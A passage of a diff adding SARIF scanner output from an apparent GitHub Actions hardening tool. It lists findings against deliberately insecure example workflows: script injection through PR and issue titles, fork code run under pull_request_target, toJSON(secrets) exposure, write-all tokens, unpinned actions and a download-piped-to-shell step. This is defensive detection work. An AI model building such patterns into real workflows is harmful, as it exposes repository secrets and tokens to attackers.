+          "level": "note",
+          "message": {
+            "text": "jobs.test \u203a step 1 (actions/checkout): Checkout leaves the GITHUB_TOKEN in `.git/config` for later steps."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 20
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-CRED-001:examples/insecure/.github/workflows/ci.yml:jobs.test \u203a step 1 (actions/checkout):Checkout leaves the GITHUB_TOKEN in `.git/config` for later steps."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "error",
+          "message": {
+            "text": "jobs.test \u203a step 2 (actions/setup-node): Action `actions/setup-node` follows branch `main`, so every push to it runs in your workflow."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 21
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/ci.yml:jobs.test \u203a step 2 (actions/setup-node):Action `actions/setup-node` follows branch `main`, so every push to it runs in your workflow."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-001",
+          "ruleIndex": 3,
+          "level": "error",
+          "message": {
+            "text": "jobs.test \u203a step \"Test\": `${{ github.head_ref }}` is expanded into the `run` script."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 24
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-001:examples/insecure/.github/workflows/ci.yml:jobs.test \u203a step \"Test\":`${{ github.head_ref }}` is expanded into the `run` script."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-002",
+          "ruleIndex": 10,
+          "level": "warning",
+          "message": {
+            "text": "jobs.test \u203a step 4 (docker://ghcr.io/example/linter:latest): Docker action `ghcr.io/example/linter:latest` is not pinned by digest."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 26
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-002:examples/insecure/.github/workflows/ci.yml:jobs.test \u203a step 4 (docker://ghcr.io/example/linter:latest):Docker action `ghcr.io/example/linter:latest` is not pinned by digest."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "error",
+          "message": {
+            "text": "jobs.release: Third-party reusable workflow `example-org/shared-workflows/.github/workflows/release.yml` is referenced by mutable ref `v2`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 30
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/ci.yml:jobs.release:Third-party reusable workflow `example-org/shared-workflows/.github/workflows/release.yml` is referenced by mutable ref `v2`."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-SEC-001",
+          "ruleIndex": 14,
+          "level": "warning",
+          "message": {
+            "text": "jobs.release: Job `release` passes every secret to `example-org/shared-workflows/.github/workflows/release.yml@v2`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 31
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-SEC-001:examples/insecure/.github/workflows/ci.yml:jobs.release:Job `release` passes every secret to `example-org/shared-workflows/.github/workflows/release.yml@v2`."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-SEC-002",
+          "ruleIndex": 15,
+          "level": "error",
+          "message": {
+            "text": "workflow: Looks like a npm token (`npm_aB3d\u2026`)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 36
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-SEC-002:examples/insecure/.github/workflows/ci.yml:workflow:Looks like a npm token (`npm_aB3d\u2026`)."
+          },
+          "properties": {
+            "severity": "critical",
+            "security-severity": "9.5"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "warning",
+          "message": {
+            "text": "jobs.publish \u203a step 1 (actions/checkout): GitHub-owned action `actions/checkout` is referenced by mutable ref `v4`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 38
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/ci.yml:jobs.publish \u203a step 1 (actions/checkout):GitHub-owned action `actions/checkout` is referenced by mutable ref `v4`."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-CRED-001",
+          "ruleIndex": 1,
+          "level": "note",
+          "message": {
+            "text": "jobs.publish \u203a step 1 (actions/checkout): Checkout leaves the GITHUB_TOKEN in `.git/config` for later steps."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 38
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-CRED-001:examples/insecure/.github/workflows/ci.yml:jobs.publish \u203a step 1 (actions/checkout):Checkout leaves the GITHUB_TOKEN in `.git/config` for later steps."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-SEC-003",
+          "ruleIndex": 16,
+          "level": "error",
+          "message": {
+            "text": "workflow: `${{ toJSON(secrets) }}` exposes every secret at once."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/ci.yml"
+                },
+                "region": {
+                  "startLine": 39
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-SEC-003:examples/insecure/.github/workflows/ci.yml:workflow:`${{ toJSON(secrets) }}` exposes every secret at once."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PERM-001",
+          "ruleIndex": 6,
+          "level": "error",
+          "message": {
+            "text": "workflow: Job(s) `deploy` run with the default token permissions. It runs on `workflow_run`, where the token is write-capable."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/deploy-preview.yml"
+                },
+                "region": {
+                  "startLine": 8
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PERM-001:examples/insecure/.github/workflows/deploy-preview.yml:workflow:Job(s) `deploy` run with the default token permissions. It runs on `workflow_run`, where the token is write-capable."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-ART-001",
+          "ruleIndex": 0,
+          "level": "error",
+          "message": {
+            "text": "jobs.deploy \u203a step 1 (dawidd6/action-download-artifact): Downloads artifacts from the triggering run with `dawidd6/action-download-artifact`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/deploy-preview.yml"
+                },
+                "region": {
+                  "startLine": 12
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-ART-001:examples/insecure/.github/workflows/deploy-preview.yml:jobs.deploy \u203a step 1 (dawidd6/action-download-artifact):Downloads artifacts from the triggering run with `dawidd6/action-download-artifact`."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "error",
+          "message": {
+            "text": "jobs.deploy \u203a step 1 (dawidd6/action-download-artifact): Third-party action `dawidd6/action-download-artifact` is referenced by mutable ref `v6`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/deploy-preview.yml"
+                },
+                "region": {
+                  "startLine": 12
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/deploy-preview.yml:jobs.deploy \u203a step 1 (dawidd6/action-download-artifact):Third-party action `dawidd6/action-download-artifact` is referenced by mutable ref `v6`."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-001",
+          "ruleIndex": 3,
+          "level": "error",
+          "message": {
+            "text": "jobs.deploy \u203a step \"Publish\": `${{ github.event.workflow_run.head_branch }}` is expanded into the `run` script. The workflow runs on `workflow_run`, so anyone who can open an issue or PR controls this value."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/deploy-preview.yml"
+                },
+                "region": {
+                  "startLine": 18
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-001:examples/insecure/.github/workflows/deploy-preview.yml:jobs.deploy \u203a step \"Publish\":`${{ github.event.workflow_run.head_branch }}` is expanded into the `run` script. The workflow runs on `workflow_run`, so anyone who can open an issue or PR controls this value."
+          },
+          "properties": {
+            "severity": "critical",
+            "security-severity": "9.5"
+          }
+        },
+        {
+          "ruleId": "GHA-PERM-001",
+          "ruleIndex": 6,
+          "level": "error",
+          "message": {
+            "text": "workflow: Job(s) `preview` run with the default token permissions. It runs on `pull_request_target`, where the token is write-capable."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/pr-preview.yml"
+                },
+                "region": {
+                  "startLine": 8
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PERM-001:examples/insecure/.github/workflows/pr-preview.yml:workflow:Job(s) `preview` run with the default token permissions. It runs on `pull_request_target`, where the token is write-capable."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "warning",
+          "message": {
+            "text": "jobs.preview \u203a step 1 (actions/checkout): GitHub-owned action `actions/checkout` is referenced by mutable ref `v4`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/pr-preview.yml"
+                },
+                "region": {
+                  "startLine": 12
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/pr-preview.yml:jobs.preview \u203a step 1 (actions/checkout):GitHub-owned action `actions/checkout` is referenced by mutable ref `v4`."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-CRED-001",
+          "ruleIndex": 1,
+          "level": "note",
+          "message": {
+            "text": "jobs.preview \u203a step 1 (actions/checkout): Checkout leaves the GITHUB_TOKEN in `.git/config` for later steps."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/pr-preview.yml"
+                },
+                "region": {
+                  "startLine": 12
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-CRED-001:examples/insecure/.github/workflows/pr-preview.yml:jobs.preview \u203a step 1 (actions/checkout):Checkout leaves the GITHUB_TOKEN in `.git/config` for later steps."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PRT-001",
+          "ruleIndex": 11,
+          "level": "error",
+          "message": {
+            "text": "jobs.preview \u203a step 1 (actions/checkout): `pull_request_target` workflow checks out `${{ github.event.pull_request.head.sha }}` and 3 more step(s) run after it, giving fork code the base repository's token and secrets."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/pr-preview.yml"
+                },
+                "region": {
+                  "startLine": 14
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PRT-001:examples/insecure/.github/workflows/pr-preview.yml:jobs.preview \u203a step 1 (actions/checkout):`pull_request_target` workflow checks out `${{ github.event.pull_request.head.sha }}` and 3 more step(s) run after it, giving fork code the base repository's token and secrets."
+          },
+          "properties": {
+            "severity": "critical",
+            "security-severity": "9.5"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-001",
+          "ruleIndex": 3,
+          "level": "error",
+          "message": {
+            "text": "jobs.preview \u203a step \"Comment on PR\": `${{ github.event.pull_request.title }}` is expanded into the `run` script. The workflow runs on `pull_request_target`, so anyone who can open an issue or PR controls this value."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/pr-preview.yml"
+                },
+                "region": {
+                  "startLine": 23
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-001:examples/insecure/.github/workflows/pr-preview.yml:jobs.preview \u203a step \"Comment on PR\":`${{ github.event.pull_request.title }}` is expanded into the `run` script. The workflow runs on `pull_request_target`, so anyone who can open an issue or PR controls this value."
+          },
+          "properties": {
+            "severity": "critical",
+            "security-severity": "9.5"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "error",
+          "message": {
+            "text": "jobs.preview \u203a step \"Deploy\": Third-party action `amondnet/vercel-action` is referenced by mutable ref `v25`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/pr-preview.yml"
+                },
+                "region": {
+                  "startLine": 29
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/pr-preview.yml:jobs.preview \u203a step \"Deploy\":Third-party action `amondnet/vercel-action` is referenced by mutable ref `v25`."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-003",
+          "ruleIndex": 5,
+          "level": "note",
+          "message": {
+            "text": "jobs.release \u203a step \"Tag\": `${{ inputs.version }}` is expanded into the `run` code."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/release.yml"
+                },
+                "region": {
+                  "startLine": 22
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-003:examples/insecure/.github/workflows/release.yml:jobs.release \u203a step \"Tag\":`${{ inputs.version }}` is expanded into the `run` code."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-003",
+          "ruleIndex": 5,
+          "level": "note",
+          "message": {
+            "text": "jobs.release \u203a step \"Tag\": `${{ inputs.version }}` is expanded into the `run` code."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/release.yml"
+                },
+                "region": {
+                  "startLine": 23
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-003:examples/insecure/.github/workflows/release.yml:jobs.release \u203a step \"Tag\":`${{ inputs.version }}` is expanded into the `run` code."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        },
+        {
+          "ruleId": "GHA-PERM-002",
+          "ruleIndex": 7,
+          "level": "error",
+          "message": {
+            "text": "workflow: The workflow grants `write-all` to every job."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/triage.yml"
+                },
+                "region": {
+                  "startLine": 9
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PERM-002:examples/insecure/.github/workflows/triage.yml:workflow:The workflow grants `write-all` to every job."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-001",
+          "ruleIndex": 3,
+          "level": "error",
+          "message": {
+            "text": "jobs.label \u203a step \"Log the issue\": `${{ github.event.issue.title }}` is expanded into the `run` script. The workflow runs on `issues`, so anyone who can open an issue or PR controls this value."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/triage.yml"
+                },
+                "region": {
+                  "startLine": 16
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-001:examples/insecure/.github/workflows/triage.yml:jobs.label \u203a step \"Log the issue\":`${{ github.event.issue.title }}` is expanded into the `run` script. The workflow runs on `issues`, so anyone who can open an issue or PR controls this value."
+          },
+          "properties": {
+            "severity": "critical",
+            "security-severity": "9.5"
+          }
+        },
+        {
+          "ruleId": "GHA-PIN-001",
+          "ruleIndex": 9,
+          "level": "warning",
+          "message": {
+            "text": "jobs.label \u203a step 2 (actions/github-script): GitHub-owned action `actions/github-script` is referenced by mutable ref `v7`."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/triage.yml"
+                },
+                "region": {
+                  "startLine": 18
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-PIN-001:examples/insecure/.github/workflows/triage.yml:jobs.label \u203a step 2 (actions/github-script):GitHub-owned action `actions/github-script` is referenced by mutable ref `v7`."
+          },
+          "properties": {
+            "severity": "medium",
+            "security-severity": "5.5"
+          }
+        },
+        {
+          "ruleId": "GHA-INJ-002",
+          "ruleIndex": 4,
+          "level": "error",
+          "message": {
+            "text": "jobs.label \u203a step 2 (actions/github-script): `${{ github.event.comment.body }}` is expanded into github-script code. The workflow runs on `issues`, so anyone who can open an issue or PR controls this value."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/triage.yml"
+                },
+                "region": {
+                  "startLine": 21
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-INJ-002:examples/insecure/.github/workflows/triage.yml:jobs.label \u203a step 2 (actions/github-script):`${{ github.event.comment.body }}` is expanded into github-script code. The workflow runs on `issues`, so anyone who can open an issue or PR controls this value."
+          },
+          "properties": {
+            "severity": "critical",
+            "security-severity": "9.5"
+          }
+        },
+        {
+          "ruleId": "GHA-ENV-001",
+          "ruleIndex": 2,
+          "level": "error",
+          "message": {
+            "text": "jobs.label \u203a step \"Notify\": `ACTIONS_ALLOW_UNSECURE_COMMANDS` is enabled."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/triage.yml"
+                },
+                "region": {
+                  "startLine": 28
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-ENV-001:examples/insecure/.github/workflows/triage.yml:jobs.label \u203a step \"Notify\":`ACTIONS_ALLOW_UNSECURE_COMMANDS` is enabled."
+          },
+          "properties": {
+            "severity": "high",
+            "security-severity": "8.0"
+          }
+        },
+        {
+          "ruleId": "GHA-RUN-002",
+          "ruleIndex": 13,
+          "level": "note",
+          "message": {
+            "text": "jobs.label \u203a step \"Notify\": Downloads a script and pipes it into a shell."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "examples/insecure/.github/workflows/triage.yml"
+                },
+                "region": {
+                  "startLine": 29
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "gha-harden/v1": "GHA-RUN-002:examples/insecure/.github/workflows/triage.yml:jobs.label \u203a step \"Notify\":Downloads a script and pipes it into a shell."
+          },
+          "properties": {
+            "severity": "low",
+            "security-severity": "3.0"
+          }
+        }
+      ],
+      "invocations": [
+        {
+          "executionSuccessful": true,
+          "toolExecutionNotifications": []
+        }
+      ]
+    }
+  ]
+}
